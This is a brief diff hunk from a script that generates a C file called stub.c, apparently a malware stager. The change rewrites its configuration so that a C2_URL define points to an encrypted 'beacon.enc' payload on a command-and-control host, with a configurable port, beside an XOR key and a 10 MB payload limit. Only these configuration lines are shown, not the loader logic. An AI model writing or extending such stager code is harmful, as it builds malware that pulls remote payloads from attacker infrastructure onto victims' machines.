@@ -6033,7 +6033,7 @@ cat > stub.c << EOF
 #pragma comment(lib, "crypt32.lib")
 
 // === CONFIGURATION ===
-#define C2_URL "http://$C2_HOST/beacon.enc"
+#define C2_URL "http://$C2_HOST:${STAGE_PORT:-80}/s/beacon.enc"
 #define XOR_KEY 0x33
 #define MAX_PAYLOAD_SIZE (1024 * 1024 * 10)  // 10 MB
 
